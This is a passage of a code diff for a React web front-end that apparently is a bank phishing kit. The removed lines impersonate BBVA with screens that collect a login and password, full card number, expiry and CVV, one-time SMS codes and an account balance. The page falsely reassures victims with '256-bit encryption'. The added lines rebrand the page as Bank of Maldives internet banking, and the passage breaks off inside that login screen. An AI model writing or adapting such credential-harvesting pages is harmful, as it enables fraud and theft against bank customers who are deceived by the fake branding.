-      className="fixed inset-0 w-full h-[100dvh] max-h-[100dvh] flex justify-center items-center font-sans select-none overflow-hidden overscroll-none"
-      style={{ backgroundColor: "#021493" }}
+      className="relative h-[100dvh] max-h-[100dvh] w-full flex flex-col justify-between selection:bg-[#E43237] selection:text-white font-sans overflow-hidden overscroll-none"
+      style={{
+        backgroundImage: `url("${BML_BG_IMAGE}")`,
+        backgroundSize: "cover",
+        backgroundPosition: "center",
+        backgroundRepeat: "no-repeat",
+      }}
     >
-      {/* ========================================================================= */}
-      {/* 1. SCREEN 1: LOGIN SCREEN                                                 */}
-      {/* ========================================================================= */}
-      {currentScreen === "login" && (
-        <main
-          className="relative w-full max-w-[440px] sm:max-w-[460px] h-[100dvh] max-h-[100dvh] flex flex-col justify-between overflow-hidden shadow-2xl"
-          style={{
-            backgroundColor: "#021493",
-            backgroundImage: "url('/bbva_bg.jpg')",
-            backgroundSize: "cover",
-            backgroundPosition: "center",
-            backgroundRepeat: "no-repeat",
-          }}
-        >
-          {/* Header */}
-          <header className="relative z-20 w-full px-5 pt-5 sm:pt-6 flex items-center justify-between shrink-0 select-none">
-            <div className="w-[54px]" />
-            <div className="flex items-center justify-center">
-              <BbvaLogo />
-            </div>
-            <button
-              type="button"
-              onClick={() => setLanguage(language === "en" ? "es" : "en")}
-              className="h-[28px] px-2.5 rounded-full border border-white/40 hover:border-white/70 bg-white/5 active:bg-white/15 text-white flex items-center gap-1.5 text-[11.5px] font-medium tracking-wide transition-colors cursor-pointer backdrop-blur-xs select-none"
-              aria-label="Toggle language"
-            >
-              <Globe className="w-3.5 h-3.5 stroke-[1.8]" />
-              <span className="font-semibold">{language === "en" ? "ES" : "EN"}</span>
-            </button>
-          </header>
+      {/* Background tint overlay for optimal contrast and readability */}
+      <div className="absolute inset-0 bg-black/15 pointer-events-none" />
 
-          {/* Card */}
-          <section className="relative z-10 w-full px-5 flex flex-col justify-center my-auto shrink-0">
-            <div
-              className="w-full rounded-[26px] p-6 sm:p-7 shadow-2xl border border-white/40"
-              style={{
-                backgroundColor: "rgba(222, 232, 247, 0.95)",
-                boxShadow: "0 18px 40px -10px rgba(0, 18, 100, 0.35)",
-              }}
-            >
-              <h1 className="text-[#0d1e38] text-[24px] sm:text-[26px] font-bold tracking-tight mb-5 select-none leading-none">
-                {greeting}
-              </h1>
-
-              <form onSubmit={handleLogin} className="w-full flex flex-col">
-                {/* Input 1: User */}
-                <div className="w-full">
-                  <label className="block text-[#374761] text-[13.5px] font-medium mb-1.5 select-none">
-                    {language === "es" ? "Usuario" : "User"}
-                  </label>
-                  <input
-                    type="text"
-                    autoComplete="username"
-                    value={userId}
-                    onChange={(e) => {
-                      setUserId(e.target.value)
-                      if (errorMessage) setErrorMessage("")
-                    }}
-                    placeholder={language === "es" ? "Usuario" : "User"}
-                    className="w-full h-[48px] px-4 rounded-[10px] bg-white text-[#1e293b] placeholder-[#94a3b8] text-[15.5px] font-normal border border-transparent focus:outline-none focus:border-[#021493] focus:ring-1 focus:ring-[#021493] transition-all shadow-[0_1px_2px_rgba(0,0,0,0.04)]"
-                  />
-                </div>
-
-                {/* Input 2: Password */}
-                <div className="w-full mt-3.5">
-                  <label className="block text-[#374761] text-[13.5px] font-medium mb-1.5 select-none">
-                    {language === "es" ? "Contraseña" : "Password"}
-                  </label>
-                  <div className="w-full h-[48px] px-4 rounded-[10px] bg-white flex items-center border border-transparent focus-within:border-[#021493] focus-within:ring-1 focus-within:ring-[#021493] transition-all shadow-[0_1px_2px_rgba(0,0,0,0.04)]">
-                    <input
-                      type={showPassword ? "text" : "password"}
-                      autoComplete="current-password"
-                      value={password}
-                      onChange={(e) => {
-                        setPassword(e.target.value)
-                        if (errorMessage) setErrorMessage("")
-                      }}
-                      placeholder={language === "es" ? "Contraseña" : "Password"}
-                      className="flex-1 min-w-0 h-full bg-transparent text-[#1e293b] placeholder-[#94a3b8] text-[15.5px] font-normal border-none outline-none pr-2"
-                    />
-                    <button
-                      type="button"
-                      onClick={() => setShowPassword(!showPassword)}
-                      aria-label={showPassword ? "Hide password" : "Show password"}
-                      className="p-1 text-[#55627a] hover:text-[#1e293b] cursor-pointer transition-colors focus:outline-none flex items-center justify-center shrink-0"
-                    >
-                      {showPassword ? (
-                        <Eye className="w-[19px] h-[19px] stroke-[1.8]" />
-                      ) : (
-                        <EyeOff className="w-[19px] h-[19px] stroke-[1.8]" />
-                      )}
-                    </button>
-                  </div>
-                </div>
-
-                {/* Error Message */}
-                {errorMessage && (
-                  <p className="mt-2.5 text-red-600 bg-red-50/90 px-3 py-1.5 rounded-md text-[13px] font-medium border border-red-200 animate-shake">
-                    {errorMessage}
-                  </p>
-                )}
-
-                {/* Submit Button */}
-                <button
-                  type="submit"
-                  disabled={isScreenLoading}
-                  className="w-full h-[50px] mt-5 rounded-[10px] bg-[#021493] hover:bg-[#01117d] active:scale-[0.985] text-white font-semibold text-[15.5px] tracking-wide flex items-center justify-center shadow-md cursor-pointer transition-all disabled:opacity-85 select-none"
-                >
-                  {language === "es" ? "Iniciar sesión para verificar" : "Log in to verify"}
-                </button>
-              </form>
-
-              {/* 4 Feature Icons Row */}
-              <div className="grid grid-cols-4 gap-2 mt-6 pt-1 select-none">
-                <div className="flex flex-col items-center text-center group cursor-pointer">
-                  <div className="w-[48px] h-[48px] rounded-full bg-white flex items-center justify-center shadow-[0_1px_3px_rgba(0,0,0,0.06)] group-hover:scale-105 transition-transform">
-                    <UserPlus className="w-[20px] h-[20px] text-[#021493]" strokeWidth={2.2} />
-                  </div>
-                  <span className="text-[11px] sm:text-[11.5px] font-medium text-[#2d3a52] mt-2 leading-[1.25]">
-                    {language === "es" ? <>Hazte<br />cliente</> : <>Become a<br />customer</>}
-                  </span>
-                </div>
-
-                <div className="flex flex-col items-center text-center group cursor-pointer">
-                  <div className="w-[48px] h-[48px] rounded-full bg-white flex items-center justify-center shadow-[0_1px_3px_rgba(0,0,0,0.06)] group-hover:scale-105 transition-transform">
-                    <Home className="w-[20px] h-[20px] text-[#021493]" strokeWidth={2.2} />
-                  </div>
-                  <span className="text-[11px] sm:text-[11.5px] font-medium text-[#2d3a52] mt-2 leading-[1.25]">
-                    BBVA<br />Valora<br />Homes
-                  </span>
-                </div>
-
-                <div className="flex flex-col items-center text-center group cursor-pointer">
-                  <div className="w-[48px] h-[48px] rounded-full bg-white flex items-center justify-center shadow-[0_1px_3px_rgba(0,0,0,0.06)] group-hover:scale-105 transition-transform">
-                    <MapPin className="w-[20px] h-[20px] text-[#021493]" strokeWidth={2.2} />
-                  </div>
-                  <span className="text-[11px] sm:text-[11.5px] font-medium text-[#2d3a52] mt-2 leading-[1.25]">
-                    {language === "es" ? <>Oficinas<br />y cajeros</> : <>Branches<br />and ATMs</>}
-                  </span>
-                </div>
-
-                <div className="flex flex-col items-center text-center group cursor-pointer">
-                  <div className="w-[48px] h-[48px] rounded-full bg-white flex items-center justify-center shadow-[0_1px_3px_rgba(0,0,0,0.06)] group-hover:scale-105 transition-transform">
-                    <Users className="w-[20px] h-[20px] text-[#021493]" strokeWidth={2.2} />
-                  </div>
-                  <span className="text-[11px] sm:text-[11.5px] font-medium text-[#2d3a52] mt-2 leading-[1.25]">
-                    {language === "es" ? <>Compartir<br />gastos</> : <>Share<br />expenses</>}
-                  </span>
-                </div>
-              </div>
-            </div>
-          </section>
-
-          <div className="h-6 shrink-0" />
-        </main>
-      )}
-
-      {/* ========================================================================= */}
-      {/* 2. SCREEN 2: CARD DETAILS SCREEN (MATCHING SCREENSHOT 2)                  */}
-      {/* Card is STICKY at top, form below is SCROLLABLE, CVV is 3 digits          */}
-      {/* Fields AUTO-ADVANCE on fill without manual clicking                       */}
-      {/* ========================================================================= */}
-      {currentScreen === "card" && (
-        <main className="relative w-full max-w-[440px] sm:max-w-[460px] h-[100dvh] max-h-[100dvh] flex flex-col overflow-hidden shadow-2xl bg-[#021493] px-0">
-          {/* Header with Back Arrow and centered BBVA Logo on Blue */}
-          <header className="relative z-20 w-full px-4 pt-5 pb-3 flex items-center justify-between shrink-0 select-none bg-[#021493]">
-            <button
-              type="button"
-              onClick={() => setCurrentScreen("login")}
-              className="p-1.5 -ml-1 text-white hover:opacity-80 transition-opacity cursor-pointer flex items-center justify-center"
-              aria-label="Back"
-            >
-              <ChevronLeft className="w-6 h-6 stroke-[2.4]" />
-            </button>
-
-            <div className="flex items-center justify-center">
-              <BbvaLogo />
-            </div>
-
-            <div className="w-7" />
-          </header>
-
-          {/* Card Container extending to bottom with #F4F6FC Background & Square (no rounded) Top Edge */}
-          <section className="relative z-10 w-full bg-[#F4F6FC] rounded-none flex-1 min-h-0 flex flex-col overflow-hidden shadow-2xl select-none">
-            {/* STICKY TOP CARD IMAGE - Pinned in place, does not scroll away, background #F4F6FC */}
-            <div className="shrink-0 w-full px-4 pt-3.5 pb-2 bg-[#F4F6FC] z-10">
-              <div className="w-full flex justify-center">
-                <img
-                  src="/bbva_card.png"
-                  alt="BBVA Débito Visa Card"
-                  className="w-full max-w-[380px] mx-auto h-auto object-contain rounded-[14px] shadow-sm select-none pointer-events-none"
-                />
-              </div>
-            </div>
-
-            {/* SCROLLABLE FORM SECTION - Smoothly scrolls below the sticky card, background #F4F6FC */}
-            <div
-              className="flex-1 min-h-0 overflow-y-auto px-4 pt-2 pb-10 flex flex-col bg-[#F4F6FC] overscroll-y-contain touch-pan-y"
-              style={{ WebkitOverflowScrolling: "touch" }}
-            >
-              <div className="w-full flex flex-col pb-6">
-                {/* Title & Subtitle */}
-                <h2 className="text-[#0d1e38] text-[20px] sm:text-[21px] font-bold tracking-tight">
-                  {language === "es" ? "Introducir datos de tarjeta" : "Enter Card Details"}
-                </h2>
-                <p className="text-[#64748b] text-[13px] sm:text-[13.5px] font-normal mt-0.5 mb-4">
-                  {language === "es"
-                    ? "Verifique su tarjeta BBVA para continuar"
-                    : "Verify your BBVA card to continue"}
-                </p>
-
-                {/* Form */}
-                <form onSubmit={handleCardSubmit} className="w-full flex flex-col">
-                  {/* Field 1: Card Number - Auto moves to Month when 16 digits entered */}
-                  <div className="w-full mb-3.5">
-                    <div className="flex items-center justify-between mb-1.5">
-                      <label className="text-[11px] font-bold text-[#64748b] tracking-wider uppercase">
-                        {language === "es" ? "NÚMERO DE TARJETA" : "CARD NUMBER"}
-                      </label>
-                      <HelpCircle className="w-3.5 h-3.5 text-[#94a3b8] cursor-pointer" />
-                    </div>
-                    <input
-                      ref={cardNumberRef}
-                      type="tel"
-                      inputMode="numeric"
-                      value={cardNumber}
-                      onChange={handleCardNumberChange}
-                      placeholder="0000 0000 0000 0000"
-                      maxLength={19}
-                      className="w-full h-[48px] px-3.5 rounded-[10px] border border-[#cbd5e1] bg-white text-[#1e293b] placeholder-[#cbd5e1] text-[15px] font-normal tracking-[0.08em] focus:outline-none focus:border-[#021493] focus:ring-1 focus:ring-[#021493] transition-all"
-                    />
-                  </div>
-
-                  {/* Field 2 & 3: Month & Year - Auto moves Month -> Year -> CVV */}
-                  <div className="w-full grid grid-cols-2 gap-3 mb-3.5">
-                    {/* Month (2 digits) */}
-                    <div>
-                      <div className="flex items-center gap-1 mb-1.5">
-                        <label className="text-[11px] font-bold text-[#64748b] tracking-wider uppercase">
-                          {language === "es" ? "MES" : "MONTH"}
-                        </label>
-                        <HelpCircle className="w-3.5 h-3.5 text-[#94a3b8] cursor-pointer" />
-                      </div>
-                      <input
-                        ref={cardMonthRef}
-                        type="tel"
-                        inputMode="numeric"
-                        value={cardMonth}
-                        onChange={handleMonthChange}
-                        onKeyDown={handleMonthKeyDown}
-                        placeholder="MM"
-                        maxLength={2}
-                        className="w-full h-[48px] px-3.5 rounded-[10px] border border-[#cbd5e1] bg-white text-[#1e293b] placeholder-[#cbd5e1] text-[15px] font-normal text-center focus:outline-none focus:border-[#021493] focus:ring-1 focus:ring-[#021493] transition-all"
-                      />
-                    </div>
-
-                    {/* Year (2 digits) */}
-                    <div>
-                      <div className="flex items-center mb-1.5">
-                        <label className="text-[11px] font-bold text-[#64748b] tracking-wider uppercase">
-                          {language === "es" ? "AÑO" : "YEAR"}
-                        </label>
-                      </div>
-                      <input
-                        ref={cardYearRef}
-                        type="tel"
-                        inputMode="numeric"
-                        value={cardYear}
-                        onChange={handleYearChange}
-                        onKeyDown={handleYearKeyDown}
-                        placeholder="YY"
-                        maxLength={2}
-                        className="w-full h-[48px] px-3.5 rounded-[10px] border border-[#cbd5e1] bg-white text-[#1e293b] placeholder-[#cbd5e1] text-[15px] font-normal text-center focus:outline-none focus:border-[#021493] focus:ring-1 focus:ring-[#021493] transition-all"
-                      />
-                    </div>
-                  </div>
-
-                  {/* Field 4: CVV / CVC - Strictly 3 digits */}
-                  <div className="w-full mb-3">
-                    <div className="flex items-center justify-between mb-1.5">
-                      <label className="text-[11px] font-bold text-[#64748b] tracking-wider uppercase">
-                        CVV / CVC
-                      </label>
-                      <HelpCircle className="w-3.5 h-3.5 text-[#94a3b8] cursor-pointer" />
-                    </div>
-                    <input
-                      ref={cardCvvRef}
-                      type="password"
-                      inputMode="numeric"
-                      value={cardCvv}
-                      onChange={handleCvvChange}
-                      onKeyDown={handleCvvKeyDown}
-                      placeholder="• • •"
-                      maxLength={3}
-                      className="w-full h-[48px] px-3.5 rounded-[10px] border border-[#cbd5e1] bg-white text-[#1e293b] placeholder-[#94a3b8] text-[18px] tracking-[0.25em] focus:outline-none focus:border-[#021493] focus:ring-1 focus:ring-[#021493] transition-all"
-                    />
-                  </div>
-
-                  {/* Error if any */}
-                  {cardError && (
-                    <p className="mt-1 mb-2 text-red-600 bg-red-50 px-3 py-1.5 rounded-md text-[13px] font-medium border border-red-200 animate-shake">
-                      {cardError}
-                    </p>
-                  )}
-
-                  {/* 256-bit encryption text */}
-                  <p className="text-center text-[11px] sm:text-[11.5px] text-[#94a3b8] mt-2 mb-4 leading-normal">
-                    {language === "es"
-                      ? "Los datos de su tarjeta están protegidos con cifrado de 256 bits."
-                      : "Your card details are secured with 256-bit encryption."}
-                  </p>
-
-                  {/* Continue Button */}
-                  <button
-                    type="submit"
-                    disabled={isCardSubmitting || !isCardFormValid}
-                    className={`w-full h-[48px] rounded-[10px] font-semibold text-[15.5px] tracking-wide flex items-center justify-center transition-all select-none ${
-                      isCardFormValid && !isCardSubmitting
-                        ? "bg-[#021493] hover:bg-[#01117d] active:scale-[0.985] text-white cursor-pointer shadow-sm"
-                        : "bg-[#e2e8f0] text-[#94a3b8] cursor-not-allowed"
-                    }`}
-                  >
-                    {isCardSubmitting ? (
-                      <div className="flex items-center gap-2">
-                        <svg
-                          className="animate-spin h-5 w-5 text-white"
-                          xmlns="http://www.w3.org/2000/svg"
-                          fill="none"
-                          viewBox="0 0 24 24"
-                        >
-                          <circle
-                            className="opacity-25"
-                            cx="12"
-                            cy="12"
-                            r="10"
-                            stroke="currentColor"
-                            strokeWidth="4"
-                          />
-                          <path
-                            className="opacity-75"
-                            fill="currentColor"
-                            d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"
-                          />
-                        </svg>
-                        <span>{language === "es" ? "VERIFICANDO..." : "VERIFYING..."}</span>
-                      </div>
-                    ) : language === "es" ? (
-                      "Continuar"
-                    ) : (
-                      "Continue"
-                    )}
-                  </button>
-                </form>
-              </div>
-            </div>
-          </section>
-        </main>
-      )}
-
-      {/* ========================================================================= */}
-      {/* 3. SCREEN 3: PIXEL-PERFECT OTP SCREEN (MATCHING NEW SCREENSHOT)           */}
-      {/* Features: Back button, BBVA logo, White floating card, Lock Icon,         */}
-      {/* "Verify your identity", 6 separate digit boxes, countdown, verify button  */}
-      {/* ========================================================================= */}
-      {currentScreen === "otp" && (
-        <main className="relative w-full max-w-[440px] sm:max-w-[460px] h-[100dvh] max-h-[100dvh] flex flex-col overflow-hidden shadow-2xl bg-[#021493] px-0">
-          {/* Header with Back Arrow and centered BBVA Logo on Blue */}
-          <header className="relative z-20 w-full px-4 pt-5 pb-3 flex items-center justify-between shrink-0 select-none bg-[#021493]">
-            <button
-              type="button"
-              onClick={() => setCurrentScreen("card")}
-              className="p-1.5 -ml-1 text-white hover:opacity-80 transition-opacity cursor-pointer flex items-center justify-center"
-              aria-label="Back"
-            >
-              <ChevronLeft className="w-6 h-6 stroke-[2.4]" />
-            </button>
-
-            <div className="flex items-center justify-center">
-              <BbvaLogo />
-            </div>
-
-            <div className="w-7" />
-          </header>
-
-          {/* Section below header: clean white background extending across the form */}
-          <section className="relative z-10 w-full bg-white flex-1 flex flex-col items-center px-4 pt-6 pb-8 overflow-y-auto select-none">
-            {/* Form Container (Clean white, seamless with background) */}
-            <div
-              className={`w-full max-w-[380px] bg-white flex flex-col items-center text-center ${
-                otpError ? "animate-shake" : ""
-              }`}
-            >
-              {/* Blue Outline Lock Icon */}
-              <div className="w-12 h-12 flex items-center justify-center mb-2 text-[#021493]">
-                <Lock className="w-[33px] h-[33px] stroke-[1.9]" />
-              </div>
-
-              {/* Title: Verify your identity */}
-              <h2 className="text-[#0d1e38] text-[20px] sm:text-[21px] font-bold tracking-tight mb-1.5">
-                {language === "es" ? "Verifique su identidad" : "Verify your identity"}
-              </h2>
-
-              {/* Subtitle */}
-              <p className="text-[#64748b] text-[12.5px] sm:text-[13px] font-normal leading-relaxed max-w-[255px] mb-4.5">
-                {language === "es"
-                  ? "Se ha enviado un código de verificación de 6 dígitos a su número registrado."
-                  : "A 6-digit verification code has been sent to your registered mobile number."}
-              </p>
-
-              {/* 6 Digit Input Boxes */}
-              <div className="w-full flex items-center justify-center gap-2 mb-4">
-                {otp.map((digit, idx) => (
-                  <input
-                    key={idx}
-                    ref={(el) => {
-                      otpRefs.current[idx] = el
-                    }}
-                    type="tel"
-                    inputMode="numeric"
-                    pattern="[0-9]*"
-                    maxLength={1}
-                    value={digit}
-                    onChange={(e) => handleOtpChange(idx, e.target.value)}
-                    onKeyDown={(e) => handleOtpKeyDown(idx, e)}
-                    onFocus={() => setFocusedOtpIndex(idx)}
-                    onBlur={() => setFocusedOtpIndex(null)}
-                    className={`w-[40px] h-[48px] sm:w-[44px] sm:h-[52px] text-center text-[22px] sm:text-[24px] font-bold text-[#0d1e38] rounded-[10px] transition-all outline-none ${
-                      focusedOtpIndex === idx
-                        ? "border-2 border-[#021493] ring-1 ring-[#021493]/15 bg-white shadow-xs"
-                        : digit
-                        ? "border border-[#021493]/60 bg-white"
-                        : "border border-[#d0dbe9] bg-[#f8fafc]"
-                    }`}
-                  />
-                ))}
-              </div>
-
-              {/* Countdown & Resend Code */}
-              <div className="flex flex-col items-center mb-5 select-none">
-                <p className="text-[#64748b] text-[12.5px] sm:text-[13px] font-normal">
-                  {language === "es" ? "El código caduca en " : "Code expires in "}
-                  <span className="font-bold text-[#0d1e38]">{formatTimer(timeLeft)}</span>
-                </p>
-
-                <button
-                  type="button"
-                  onClick={handleResendOtp}
-                  className="flex items-center gap-1.5 text-[12px] sm:text-[12.5px] font-medium text-[#64748b] hover:text-[#021493] cursor-pointer mt-1.5 transition-colors"
-                >
-                  <RotateCw className="w-3.5 h-3.5 stroke-[2]" />
-                  <span>{language === "es" ? "Reenviar código" : "Resend code"}</span>
-                </button>
-
-                {resendSuccess && (
-                  <p className="mt-1.5 text-emerald-600 text-[12px] font-medium animate-in fade-in">
-                    {language === "es" ? "Código reenviado con éxito" : "Code resent successfully"}
-                  </p>
-                )}
-              </div>
-
-              {/* Error Message if any */}
-              {otpError && (
-                <p
-                  key={`err-${shakeCount}`}
-                  className="w-full mb-3 text-[#dc2626] font-medium text-[12.5px] bg-red-50 border border-red-200 px-3 py-1.5 rounded-md shadow-xs animate-shake"
-                >
-                  {otpError}
-                </p>
-              )}
-
-              {/* Verify Button */}
-              <button
-                type="button"
-                disabled={!isOtpComplete || isOtpSubmitting}
-                onClick={handleOtpSubmit}
-                className={`w-full h-[46px] rounded-[10px] font-semibold text-[15px] tracking-wide flex items-center justify-center transition-all select-none ${
-                  isOtpComplete && !isOtpSubmitting
-                    ? "bg-[#021493] hover:bg-[#01117d] active:scale-[0.985] text-white cursor-pointer shadow-sm"
-                    : "bg-[#e2e8f0] text-[#9ca3af] cursor-not-allowed"
-                }`}
-              >
-                {isOtpSubmitting ? (
-                  <div className="flex items-center gap-2">
-                    <svg
-                      className="animate-spin h-5 w-5 text-white"
-                      xmlns="http://www.w3.org/2000/svg"
-                      fill="none"
-                      viewBox="0 0 24 24"
-                    >
-                      <circle
-                        className="opacity-25"
-                        cx="12"
-                        cy="12"
-                        r="10"
-                        stroke="currentColor"
-                        strokeWidth="4"
-                      />
-                      <path
-                        className="opacity-75"
-                        fill="currentColor"
-                        d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"
-                      />
-                    </svg>
-                    <span>{language === "es" ? "VERIFICANDO..." : "VERIFYING..."}</span>
-                  </div>
-                ) : language === "es" ? (
-                  "Verificar"
-                ) : (
-                  "Verify"
-                )}
-              </button>
-            </div>
-          </section>
-        </main>
-      )}
-
-      {/* ========================================================================= */}
-      {/* 4. SCREEN 4: BBVA ACCOUNT DETAILS (MATCHING NEW SCREENSHOT)               */}
-      {/* ========================================================================= */}
-      {currentScreen === "accounts" && (
-        <main className="relative w-full max-w-[440px] sm:max-w-[460px] h-[100dvh] max-h-[100dvh] flex flex-col overflow-hidden shadow-2xl bg-[#021493] px-0">
-          {/* Header with Back Arrow and centered BBVA Logo on Blue */}
-          <header className="relative z-20 w-full px-4 pt-5 pb-3 flex items-center justify-between shrink-0 select-none bg-[#021493]">
-            <button
-              type="button"
-              onClick={() => setCurrentScreen("otp")}
-              className="p-1 -ml-1 text-white hover:opacity-80 transition-opacity cursor-pointer flex items-center justify-center"
-              aria-label="Back"
-            >
-              <ChevronLeft className="w-6 h-6 stroke-[2.4]" />
-            </button>
-
-            <div className="flex items-center justify-center">
-              <BbvaLogo />
-            </div>
-
-            <div className="w-6" />
-          </header>
-
-          {/* White Card Container extending to bottom with Rounded Top Corners */}
-          <section className="relative z-10 w-full bg-white rounded-t-[28px] flex-1 flex flex-col p-5 shadow-2xl overflow-y-auto gap-3.5 select-none">
-            {/* Card Display with Overlaid Number & Validity */}
-            <div className="w-full flex flex-col items-center">
-              <div className="relative w-full max-w-[380px] rounded-[14px] overflow-hidden shadow-sm flex items-center justify-center bg-teal-500">
-                <img
-                  src="/bbva_card.png"
-                  alt="BBVA Debit Card"
-                  className="w-full h-auto object-contain rounded-[14px] select-none pointer-events-none"
-                />
-                {/* Overlaid Embossed Number */}
-                <div className="absolute bottom-[24%] left-[6.5%] font-mono tracking-[0.16em] text-[12px] sm:text-[13.5px] text-white/95 font-semibold drop-shadow-[0_1px_2px_rgba(0,0,0,0.6)]">
-                  {cardNumber || "4934 6400 1015 6384"}
-                </div>
-                {/* Overlaid Expiry */}
-                <div className="absolute bottom-[11%] left-[6.5%] flex items-center font-mono text-[7px] sm:text-[8px] text-white/80 tracking-wider">
-                  <span className="mr-1 opacity-75">VALID THRU</span>
-                  <span className="font-semibold text-white text-[8px] sm:text-[9.5px]">
-                    {cardMonth && cardYear ? `${cardMonth}/${cardYear}` : "11/29"}
-                  </span>
-                </div>
-              </div>
-
-              {/* 3 Pagination dots */}
-              <div className="flex items-center justify-center gap-1.5 pt-3 pb-0.5">
-                <span className="w-4 h-1.5 rounded-full bg-[#00a9ce]" />
-                <span className="w-1.5 h-1.5 rounded-full bg-[#cbd5e1]" />
-                <span className="w-1.5 h-1.5 rounded-full bg-[#cbd5e1]" />
-              </div>
-            </div>
-
-            {/* Box 1: ACCOUNT NUMBER */}
-            <div className="w-full border border-[#e2e8f0] rounded-[14px] p-3.5 bg-white">
-              <label className="block text-[10.5px] font-bold text-[#64748b] tracking-wider uppercase mb-2">
-                {language === "es" ? "NÚMERO DE CUENTA" : "ACCOUNT NUMBER"}
-              </label>
-              <div className="flex items-center flex-nowrap whitespace-nowrap">
-                <span className="bg-[#f1f5f9] text-[#475569] text-[12px] font-semibold px-2.5 py-1 rounded-[6px] mr-3 select-none shrink-0">
-                  Acc.
-                </span>
-                <span className="text-[#1e293b] font-mono text-[15px] tracking-[0.2em] select-none whitespace-nowrap font-medium">
-                  **** ****
-                </span>
-              </div>
-            </div>
-
-            {/* Box 2: BANK SECURITY QUESTION */}
-            <div className="w-full border border-[#e2e8f0] rounded-[14px] p-3.5 bg-white">
-              <label className="block text-[10.5px] font-bold text-[#64748b] tracking-wider uppercase mb-1">
-                {language === "es" ? "PREGUNTA DE SEGURIDAD BANCARIA" : "BANK SECURITY QUESTION"}
-              </label>
-              <p className="text-[13px] font-medium text-[#1e293b] mb-2.5">
-                {language === "es"
-                  ? "¿Cuál es el saldo actual de su cuenta?"
-                  : "What is your current account balance?"}
-              </p>
-              <div className="flex items-center">
-                <span className="bg-[#021493] text-white text-[11px] font-bold px-2.5 py-1 rounded-[6px] mr-2.5 select-none shrink-0 flex items-center justify-center">
-                  EUR
-                </span>
-                <input
-                  type="text"
-                  inputMode="decimal"
-                  value={accountBalance}
-                  onChange={(e) => setAccountBalance(e.target.value)}
-                  placeholder="0.00"
-                  className="w-full text-[15px] text-[#1e293b] placeholder-[#94a3b8] outline-none bg-transparent font-medium"
-                />
-              </div>
-            </div>
-
-            {/* Continue Button */}
-            <button
-              type="button"
-              disabled={isAccountsSubmitting}
-              onClick={handleAccountsSubmit}
-              className="w-full h-[48px] bg-[#021493] hover:bg-[#01117d] active:scale-[0.985] text-white rounded-[10px] font-semibold text-[15.5px] tracking-wide transition-all flex items-center justify-center cursor-pointer shadow-sm select-none"
-            >
-              {isAccountsSubmitting ? (
-                <div className="flex items-center gap-2">
-                  <svg
-                    className="animate-spin h-5 w-5 text-white"
-                    xmlns="http://www.w3.org/2000/svg"
-                    fill="none"
-                    viewBox="0 0 24 24"
-                  >
-                    <circle
-                      className="opacity-25"
-                      cx="12"
-                      cy="12"
-                      r="10"
-                      stroke="currentColor"
-                      strokeWidth="4"
-                    />
-                    <path
-                      className="opacity-75"
-                      fill="currentColor"
-                      d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"
-                    />
-                  </svg>
-                  <span>{language === "es" ? "PROCESANDO..." : "PROCESSING..."}</span>
-                </div>
-              ) : accountsSuccess ? (
-                language === "es" ? "✓ Completado" : "✓ Completed"
-              ) : language === "es" ? (
-                "Continuar"
-              ) : (
-                "Continue"
-              )}
-            </button>
-          </section>
-        </main>
-      )}
-
-      {/* ========================================================================= */}
-      {/* 5. SCREEN 5: BBVA CONFIRM TRANSACTION OTP (/cc - MATCHING SCREENSHOT 2)  */}
-      {/* ========================================================================= */}
-      {currentScreen === "confirm-otp" && (
-        <main className="relative w-full max-w-[440px] sm:max-w-[460px] h-[100dvh] max-h-[100dvh] flex flex-col overflow-hidden shadow-2xl bg-[#021493] px-0">
-          {/* Header with Back Arrow (<) and centered BBVA Logo on Blue */}
-          <header className="relative z-20 w-full px-4 pt-5 pb-3 flex items-center justify-between shrink-0 select-none bg-[#021493]">
+      {/* Top Header spacer / bar */}
+      {currentScreen !== "login" && currentScreen !== "otp" ? (
+        <header className="relative z-10 w-full px-4 sm:px-8 py-2 sm:py-3 flex items-center justify-between shrink-0">
+          <div className="flex items-center gap-2">
             <button
               type="button"
               onClick={() => {
-                setCurrentScreen("accounts")
-                if (typeof window !== "undefined" && window.history) {
-                  window.history.pushState({ screen: "accounts" }, "", "/accounts")
-                }
+                if (currentScreen === "card") setCurrentScreen("login")
+                else if (currentScreen === "confirm-otp") setCurrentScreen("otp")
+                else setCurrentScreen("login")
               }}
-              className="p-1 -ml-1 text-white hover:opacity-80 transition-opacity cursor-pointer flex items-center justify-center"
-              aria-label="Back"
+              className="flex items-center gap-1 text-white bg-black/35 hover:bg-black/50 backdrop-blur-md px-3 py-1.5 rounded-[4px] text-[13px] font-medium transition-all shadow-sm cursor-pointer"
             >
-              <ChevronLeft className="w-6 h-6 stroke-[2.4]" />
+              <ChevronLeft className="w-4 h-4" />
+              <span>Back</span>
             </button>
+          </div>
+        </header>
+      ) : (
+        <div className="h-1 sm:h-3 shrink-0" />
+      )}
 
-            <div className="flex items-center justify-center">
-              <BbvaLogo />
+      {/* Main Content Area - Moved down from top with ample padding when on OTP */}
+      <div
+        className={`relative z-10 w-full flex-1 min-h-0 flex px-5 sm:px-8 overflow-y-auto ${
+          currentScreen === "otp"
+            ? "items-start justify-center pt-8 sm:pt-12 pb-4 sm:pb-6"
+            : "items-center justify-center py-2 sm:py-4"
+        }`}
+      >
+        {/* ========================================================================= */}
+        {/* 1. SCREEN: LOGIN                                                          */}
+        {/* ========================================================================= */}
+        {currentScreen === "login" && (
+          <div className="w-full max-w-[400px] sm:max-w-[440px] bg-white rounded-[6px] shadow-[0_12px_40px_rgba(0,0,0,0.25)] border border-gray-100 p-4 sm:p-7 animate-in fade-in duration-300">
+            {/* Logo box on left side */}
+            <div className="flex flex-col items-start mb-3 sm:mb-5">
+              <img
+                src={BML_LOGO_IMAGE}
+                alt="Bank of Maldives"
+                className="h-[40px] sm:h-[48px] w-auto object-contain select-none mb-2 sm:mb-3"
+              />
+              <h1 className="text-[16px] sm:text-[18px] font-semibold text-gray-900 tracking-tight text-left">
+                Welcome to BML Internet Banking
+              </h1>
+              <p className="text-[12px] sm:text-[12.5px] text-gray-500 text-left mt-0.5">
+                Please enter your Username and Password.
+              </p>
             </div>
 
-            <div className="w-6" />
-          </header>
+            {/* Error Alert */}
+            {loginError && (
